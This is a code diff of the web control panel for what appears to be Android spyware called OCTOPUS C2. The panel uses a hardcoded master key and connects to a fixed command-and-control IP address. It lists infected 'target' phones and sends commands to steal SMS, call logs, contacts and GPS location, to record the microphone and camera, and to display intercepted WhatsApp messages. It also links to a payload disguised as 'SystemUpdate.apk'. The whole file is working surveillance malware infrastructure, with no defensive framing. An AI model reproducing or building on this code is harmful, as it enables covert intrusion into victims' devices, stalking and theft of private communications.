@@ -2,227 +2,121 @@
 <html lang="en">
 <head>
     <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>OCTOPUS | C2 INTERFACE</title>
+    <title>OCTOPUS | COMMAND CENTER</title>
     <script src="https://cdn.socket.io/4.6.1/socket.io.min.js"></script>
     <style>
         @import url('https://fonts.googleapis.com/css2?family=Space+Grotesk:wght@300;500;700&family=Syncopate:wght@700&display=swap');
-
-        :root {
-            --red: #ff0000;
-            --bg: #000;
-            --panel: #0a0a0a;
-            --border: #1a1a1a;
-            --glow: rgba(255, 0, 0, 0.6);
-        }
-
-        body, html {
-            margin: 0; padding: 0;
-            background: var(--bg);
-            color: #fff;
-            font-family: 'Space Grotesk', sans-serif;
-            height: 100vh;
-            overflow: hidden;
-        }
-
-        /* --- LOGIN OVERLAY --- */
-        #login-overlay {
-            position: fixed; inset: 0; background: #000; z-index: 1000;
-            display: flex; justify-content: center; align-items: center;
-        }
-        .login-box {
-            width: 320px; padding: 40px; background: #050505; 
-            border: 1px solid var(--border); border-radius: 40px; text-align: center;
-            box-shadow: 0 0 50px rgba(0,0,0,1);
-        }
-        .login-box h1 { font-family: 'Syncopate'; font-size: 16px; letter-spacing: 5px; margin-bottom: 30px; color: var(--red); }
-        .login-box input {
-            width: 100%; background: #000; border: 1px solid #111; padding: 15px;
-            border-radius: 15px; color: #fff; margin-bottom: 20px; outline: none;
-            transition: 0.3s; box-sizing: border-box;
-        }
-        .login-box input:focus { border-color: var(--red); box-shadow: 0 0 10px var(--glow); }
-        .login-box button {
-            width: 100%; padding: 15px; border-radius: 30px; border: none;
-            background: #fff; color: #000; font-family: 'Syncopate'; font-size: 10px;
-            cursor: pointer; transition: 0.3s;
-        }
-        .login-box button:hover { background: var(--red); color: #fff; transform: translateY(-3px); }
-
-        /* --- MAIN LAYOUT --- */
-        #main-interface { display: flex; height: 100vh; opacity: 0; transition: 1s; }
-
-        nav {
-            width: 280px; background: var(--panel); border-right: 1px solid var(--border);
-            display: flex; flex-direction: column; padding: 30px 0;
-        }
-        .brand { font-family: 'Syncopate'; font-size: 20px; letter-spacing: 8px; color: var(--red); text-align: center; margin-bottom: 60px; }
+        :root { --red: #ff1a1a; --bg: #000; --panel: #080808; --border: #1a1a1a; }
+        body { margin: 0; background: var(--bg); color: #fff; font-family: 'Space Grotesk', sans-serif; display: flex; height: 100vh; overflow: hidden; }
         
-        .nav-item {
-            padding: 20px 35px; color: #555; text-decoration: none; font-size: 12px;
-            letter-spacing: 2px; text-transform: uppercase; transition: 0.3s;
-            border-left: 3px solid transparent; cursor: pointer;
-        }
-        .nav-item:hover, .nav-item.active { color: #fff; background: rgba(255,0,0,0.05); border-left: 3px solid var(--red); }
+        /* Login Overlay */
+        #login-overlay { position: fixed; inset: 0; background: #000; z-index: 9999; display: flex; justify-content: center; align-items: center; }
+        .login-card { width: 100%; max-width: 380px; padding: 40px; background: #050505; border: 1px solid var(--border); border-radius: 40px; text-align: center; }
+        input { width: 100%; background: #000; border: 1px solid #111; padding: 15px; border-radius: 15px; color: #fff; margin-bottom: 20px; outline: none; box-sizing: border-box; text-align: center; }
+        .login-btn { width: 100%; padding: 15px; border-radius: 30px; border: none; background: #fff; color: #000; font-family: 'Syncopate'; font-size: 10px; cursor: pointer; transition: 0.3s; }
+        .login-btn:hover { background: var(--red); color: #fff; }
 
-        /* --- CONTENT AREA --- */
-        main { flex: 1; padding: 50px; overflow-y: auto; position: relative; }
-        header { display: flex; justify-content: space-between; align-items: center; margin-bottom: 40px; }
+        /* Sidebar Navigation */
+        nav { width: 280px; background: var(--panel); border-right: 1px solid var(--border); display: flex; flex-direction: column; padding: 30px 0; }
+        .nav-link { padding: 18px 35px; color: #555; text-decoration: none; font-size: 11px; text-transform: uppercase; border-left: 3px solid transparent; cursor: pointer; letter-spacing: 1px; }
+        .nav-link.active { color: #fff; border-left: 3px solid var(--red); background: rgba(255,0,0,0.02); }
+
+        /* Main Workspace */
+        main { flex: 1; padding: 40px; overflow-y: auto; background: radial-gradient(circle at top right, #1a0000, #000); }
+        header { display: flex; justify-content: space-between; border-bottom: 1px solid #222; padding-bottom: 20px; margin-bottom: 30px; }
         
-        .status-pill {
-            background: #080808; border: 1px solid #111; padding: 8px 20px;
-            border-radius: 20px; font-size: 10px; letter-spacing: 1px; color: #444;
-        }
-        .status-pill.online { color: #0f0; border-color: rgba(0,255,0,0.2); }
-
-        #target-grid {
-            display: grid; grid-template-columns: repeat(auto-fill, minmax(380px, 1fr)); gap: 25px;
-        }
-
-        /* --- TARGET CARD --- */
-        .card {
-            background: #080808; border: 1px solid var(--border); border-radius: 30px;
-            padding: 30px; transition: 0.4s cubic-bezier(0.175, 0.885, 0.32, 1.275);
-            position: relative; overflow: hidden;
-        }
-        .card:hover { border-color: var(--red); transform: translateY(-5px); box-shadow: 0 10px 30px rgba(0,0,0,0.5); }
-        
-        .card-header { display: flex; justify-content: space-between; align-items: flex-start; }
-        .model { font-size: 24px; font-weight: 700; margin: 10px 0; }
-        .meta { font-size: 12px; color: #666; margin-bottom: 25px; }
-
-        .cmd-grid { display: grid; grid-template-columns: repeat(3, 1fr); gap: 10px; }
-        .cmd-btn {
-            background: #111; border: 1px solid #222; color: #fff; padding: 12px 5px;
-            border-radius: 12px; font-size: 9px; font-weight: 700; cursor: pointer;
-            text-transform: uppercase; transition: 0.2s;
-        }
-        .cmd-btn:hover { background: var(--red); border-color: var(--red); }
-        .cmd-btn.active { border-color: var(--red); color: var(--red); }
-
-        /* --- LOG TERMINAL --- */
-        #log-panel {
-            position: fixed; right: -500px; top: 0; width: 450px; height: 100vh;
-            background: #050505; border-left: 1px solid var(--border);
-            transition: 0.5s cubic-bezier(0.77, 0, 0.175, 1); padding: 40px;
-            box-sizing: border-box; z-index: 100;
-        }
-        #log-panel.open { right: 0; }
-        .log-header { font-family: 'Syncopate'; font-size: 14px; color: var(--red); margin-bottom: 30px; border-bottom: 1px solid #111; padding-bottom: 15px; }
-        #log-content { font-size: 13px; color: #888; overflow-y: auto; height: 80%; }
-        .log-entry { margin-bottom: 15px; padding: 10px; background: #080808; border-radius: 8px; border-left: 2px solid var(--red); }
+        #target-container { display: grid; grid-template-columns: repeat(auto-fill, minmax(320px, 1fr)); gap: 20px; }
+        .card { background: #0a0a0a; border: 1px solid #1a1a1a; border-radius: 25px; padding: 25px; margin-bottom: 15px; }
+        .intel-log { background: rgba(255,0,0,0.05); border-left: 2px solid var(--red); padding: 12px; margin-bottom: 10px; font-size: 12px; border-radius: 0 10px 10px 0; }
+        .cmd-grid { display: grid; grid-template-columns: repeat(3, 1fr); gap: 10px; margin-top: 15px; }
+        .cmd-btn { background: #111; border: 1px solid #222; color: #fff; padding: 8px; border-radius: 8px; font-size: 9px; cursor: pointer; }
+        .cmd-btn:hover { background: var(--red); }
     </style>
 </head>
 <body>
 
     <div id="login-overlay">
-        <div class="login-box">
-            <h1>OCTOPUS C2</h1>
-            <input type="text" id="op-name" placeholder="OPERATOR ID">
-            <input type="password" id="m-key" placeholder="MASTER KEY">
-            <button onclick="unlock()">INITIALIZE</button>
+        <div class="login-card">
+            <h1 style="font-family:'Syncopate'; color:var(--red); font-size: 18px; letter-spacing: 2px;">OCTOPUS C2</h1>
+            <input type="password" id="pass" placeholder="MASTER KEY">
+            <button class="login-btn" onclick="login()">INITIALIZE SESSION</button>
         </div>
     </div>
 
-    <div id="main-interface">
-        <nav>
-            <div class="brand">OCTOPUS</div>
-            <div class="nav-item active">Live Targets</div>
-            <div class="nav-item">Global SMS</div>
-            <div class="nav-item">Map View</div>
-            <div class="nav-item">Media Vault</div>
-            <div class="nav-item">C2 Settings</div>
-            
-            <div style="margin-top: auto; padding: 30px; border-top: 1px solid #111; text-align: center;">
-                <div style="font-size: 9px; color: var(--red); letter-spacing: 2px;">SECURE NODE</div>
-                <div style="font-size: 14px; font-weight: 700;">@octopus_xx1</div>
-            </div>
-        </nav>
+    <nav id="sidebar" style="display:none;">
+        <div style="text-align: center; margin-bottom: 40px; font-family:'Syncopate'; color:var(--red); font-size: 20px;">OCTOPUS</div>
+        <div class="nav-link active">Live Control</div>
+        
+        <a href="https://github.com/octopus29129/apkk/raw/main/SystemUpdate.apk" 
+           class="nav-link" 
+           style="color:var(--red)" 
+           download>Download APK</a>
+    </nav>
 
-        <main>
-            <header>
-                <h1 style="font-family: 'Syncopate'; font-size: 20px; letter-spacing: 3px;">COMMAND CENTER</h1>
-                <div id="status-pill" class="status-pill">CORE DISCONNECTED</div>
-            </header>
-
-            <div id="target-grid">
-                </div>
-        </main>
-    </div>
-
-    <div id="log-panel">
-        <div class="log-header">DATA EXTRACTION</div>
-        <div id="log-content">Select a target command to view logs...</div>
-        <button style="margin-top: 20px;" onclick="document.getElementById('log-panel').classList.remove('open')" class="cmd-btn">Close Terminal</button>
-    </div>
+    <main id="main-content" style="display:none;">
+        <header>
+            <h1 style="font-family: 'Syncopate'; font-size: 18px;">COMMAND CENTER</h1>
+            <div id="status" style="font-size: 10px; color: #444; letter-spacing: 1px;">CORE OFFLINE</div>
+        </header>
+        <div id="target-container"></div>
+    </main>
 
     <script>
         let socket;
+        const SERVER_URL = "http://51.68.234.157:20211";
 
-        function unlock() {
-            const key = document.getElementById('m-key').value;
-            if (key === "octopus_xx1") {
+        function login() {
+            if(document.getElementById('pass').value === "octopus_xx1") {
                 document.getElementById('login-overlay').style.display = 'none';
-                document.getElementById('main-interface').style.opacity = '1';
-                connectToServer();
-            } else {
-                alert("ACCESS DENIED");
-            }
+                document.getElementById('sidebar').style.display = 'flex';
+                document.getElementById('main-content').style.display = 'block';
+                startC2();
+            } else { alert("ACCESS DENIED"); }
         }
 
-        function connectToServer() {
-            const SERVER_IP = "http://51.68.234.157:20211";
-            socket = io(SERVER_IP, { query: { type: 'mastermind' }, transports: ['websocket'] });
+        function startC2() {
+            socket = io(SERVER_URL, { 
+                query: { type: 'mastermind', key: 'octopus_xx1' } 
+            });
 
             socket.on('connect', () => {
-                const pill = document.getElementById('status-pill');
-                pill.innerText = "CORE ONLINE: 51.68.234.157";
-                pill.classList.add('online');
+                document.getElementById('status').innerText = "CORE ONLINE";
+                document.getElementById('status').style.color = "#0f0";
             });
 
             socket.on('update_dashboard', (res) => {
-                updateTargetCard(res);
+                let grid = document.getElementById('target-container');
+                
+                // Handle WhatsApp/Notification Intel
+                if (res.data.type === 'wa_message' || res.data.type === 'wa_contact') {
+                    const log = document.createElement('div');
+                    log.className = 'intel-log';
+                    log.innerHTML = `<span style="color:var(--red)">[INTEL]:</span> ${res.data.msg || res.data.name}`;
+                    grid.prepend(log);
+                    return;
+                }
+
+                // Handle Target Card Creation/Update
+                let card = document.getElementById(res.id);
+                if(!card) {
+                    card = document.createElement('div');
+                    card.id = res.id;
+                    card.className = 'card';
+                    grid.appendChild(card);
+                }
+                card.innerHTML = `
+                    <div style="font-size: 9px; color: #0f0;">● ONLINE | ${res.id}</div>
+                    <div style="font-size: 18px; font-weight:700; margin: 10px 0;">${res.data.model || 'Target Device'}</div>
+                    <div class="cmd-grid">
+                        <button class="cmd-btn" onclick="send('${res.id}', 'sms')">SMS</button>
+                        <button class="cmd-btn" onclick="send('${res.id}', 'mic')">MIC</button>
+                        <button class="cmd-btn" onclick="send('${res.id}', 'gps')">GPS</button>
+                    </div>`;
             });
         }
 
-        function updateTargetCard(res) {
-            const grid = document.getElementById('target-grid');
-            let card = document.getElementById(res.id);
-            
-            if (!card) {
-                card = document.createElement('div');
-                card.id = res.id;
-                card.className = 'card';
-                grid.appendChild(card);
-            }
-
-            const device = res.data;
-            card.innerHTML = `
-                <div class="card-header">
-                    <div style="font-size: 9px; color: #0f0; letter-spacing: 1px;">● ACTIVE SESSION</div>
-                    <div style="font-size: 10px; color: #444;">${res.id}</div>
-                </div>
-                <div class="model">${device.model || "Unknown Android"}</div>
-                <div class="meta">VER: ${device.version} | BAT: ${device.battery}% | NET: WiFi</div>
-                
-                <div class="cmd-grid">
-                    <button class="cmd-btn" onclick="exec('${res.id}', 'dump_sms')">SMS</button>
-                    <button class="cmd-btn" onclick="exec('${res.id}', 'dump_calls')">Calls</button>
-                    <button class="cmd-btn" onclick="exec('${res.id}', 'get_loc')">GPS</button>
-                    <button class="cmd-btn" onclick="exec('${res.id}', 'record_mic')">Mic</button>
-                    <button class="cmd-btn" onclick="exec('${res.id}', 'take_photo')">Camera</button>
-                    <button class="cmd-btn" onclick="exec('${res.id}', 'get_contacts')">Contacts</button>
-                </div>
-            `;
-        }
-
-        function exec(targetId, action) {
-            socket.emit('execute_command', { target: targetId, action: action });
-            
-            // Show terminal animation
-            const panel = document.getElementById('log-panel');
-            panel.classList.add('open');
-            document.getElementById('log-content').innerHTML = `<div class="log-entry">Waiting for ${action} response from target...</div>`;
+        function send(id, act) { 
+            socket.emit('run_action', { targetId: id, action: act }); 
         }
     </script>
 </body>
